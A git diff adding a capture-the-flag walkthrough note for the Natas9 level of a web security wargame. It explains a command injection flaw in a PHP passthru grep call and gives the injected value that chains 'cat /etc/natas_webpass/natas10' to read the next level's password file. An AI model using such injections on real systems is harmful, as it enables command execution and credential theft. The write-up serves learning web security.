@@ -57,3 +57,17 @@ oubWYf2kBq
 This is the secret to submit
 
 #### Natas9
+Viewing the source code and using the site:
+passthru("grep -i $key dictionary.txt");
+serves as the vulnerability using $key as the input
+changing key to something like: "asdf"; (command);" allows us to gather more information by essentially forcing the site to run the separate commands:
+
+grep -i asdf; (returns nothing)
+(command); (allows user input of commands)
+dictionary.txt (does nothing)
+
+We can use a similar strategy to Natas7 to input
+"asdf"; cat /etc/natas_webpass/natas10;
+and return the password of the next level
+
+#### Natas10
